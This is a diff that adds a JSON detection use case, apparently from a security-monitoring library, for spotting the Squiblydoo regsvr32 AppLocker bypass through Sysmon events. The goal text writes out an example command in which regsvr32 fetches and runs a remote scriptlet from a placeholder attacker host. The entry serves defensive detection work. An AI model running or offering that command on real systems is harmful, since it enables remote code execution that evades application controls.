@@ -1,0 +1,68 @@
+{
+  "kind": "SecurityGoal",
+  "id": "goal-end-win-025",
+  "name": "Regsvr32 AppLocker Bypass via Squiblydoo",
+  "spec": {
+    "title": "Regsvr32 AppLocker Bypass via Squiblydoo",
+    "goal": "The Squiblydoo technique uses regsvr32.exe (a signed Windows binary) to download and execute remote COM scriptlet files (.sct) over HTTP/HTTPS, bypassing AppLocker and Software Restriction Policies since regsvr32.exe is in the Windows folder and implicitly trusted. The command pattern is: regsvr32 /s /n /u /i:http://attacker.com/payload.sct scrobj.dll. This use case detects Sysmon EventID 1 for regsvr32.exe invocations containing /i: with a URL argument, EventID 3 for outbound network connections from regsvr32.exe, and child process creation from regsvr32.exe (indicating the scriptlet spawned additional processes). Any regsvr32.exe connecting to external addresses should be treated as suspicious regardless of argument patterns.",
+    "domain": "endpoint",
+    "severity": "high",
+    "mitre": [
+      "T1218.010"
+    ],
+    "platforms": [
+      "Windows"
+    ],
+    "dataSources": [
+      "Windows Sysmon"
+    ],
+    "tables": [
+      "warsoc_endpoint_security.edr_process_events"
+    ],
+    "rules": [
+      "escu-070e9b80-6252-11eb-ae93-0242ac130002",
+      "sigma-2dd2c217-bf68-437a-b57c-fe9fd01d5de8",
+      "sigma-327ff235-94eb-4f06-b9de-aaee571324be",
+      "sigma-867356ee-9352-41c9-a8f2-1be690d78216",
+      "sigma-88a87a10-384b-4ad7-8871-2f9bf9259ce5"
+    ],
+    "falsePositives": "Regsvr32.exe is legitimately used to register and unregister COM DLLs during software installation and removal. Legitimate uses do not involve HTTP/HTTPS URLs in the /i: argument or outbound network connections. Any network connection from regsvr32.exe should be treated as suspicious. Alert suppression should be limited to known software installation workflows verified through change management records.",
+    "references": [
+      {
+        "title": "MITRE ATT&CK: Signed Binary Proxy Execution: Regsvr32",
+        "url": "https://attack.mitre.org/techniques/T1218/010/"
+      },
+      {
+        "title": "LOLBAS Project: Regsvr32",
+        "url": "https://lolbas-project.github.io/lolbas/Binaries/Regsvr32/"
+      },
+      {
+        "title": "Sigma Rule: Regsvr32 Network Activity",
+        "url": "https://github.com/Neo23x0/sigma/blob/master/rules/windows/process_creation/proc_creation_win_regsvr32_network_activity.yml"
+      },
+      {
+        "title": "Carbon Black: Squiblydoo Attack",
+        "url": "https://www.carbonblack.com/blog/squiblydoo-the-attack-that-made-windows-less-secure/"
+      },
+      {
+        "title": "Red Team Notes: Regsvr32 Squiblydoo",
+        "url": "https://www.ired.team/offensive-security/defense-evasion/t1218.010-regsvr32-signed-binary"
+      }
+    ],
+    "tags": [
+      "regsvr32",
+      "squiblydoo",
+      "applocker-bypass",
+      "lolbin",
+      "signed-binary-proxy",
+      "windows",
+      "t1218",
+      "ta0005"
+    ],
+    "source": {
+      "name": "SIEM/SOAR Use Case Library",
+      "id": "UC-END-WIN-025",
+      "license": "Apache-2.0"
+    }
+  }
+}
